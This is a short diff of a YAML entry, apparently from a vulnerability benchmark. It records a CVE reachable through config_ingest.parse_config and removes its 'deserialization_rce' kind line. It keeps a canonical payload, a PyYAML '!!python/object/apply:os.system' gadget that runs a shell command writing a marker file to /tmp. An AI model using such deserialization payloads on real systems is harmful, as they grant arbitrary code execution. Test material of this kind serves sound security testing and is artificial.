@@ -22,8 +22,6 @@ cve:
     - config_ingest.parse_config
     transitive: true
   exploit:
-    kind: deserialization_rce
-    expected_effect: arbitrary_code_execution
     canonical_payload: '!!python/object/apply:os.system ["printf VEXDS_HIT > /tmp/vexds_hit_f7_8"]
 
       '
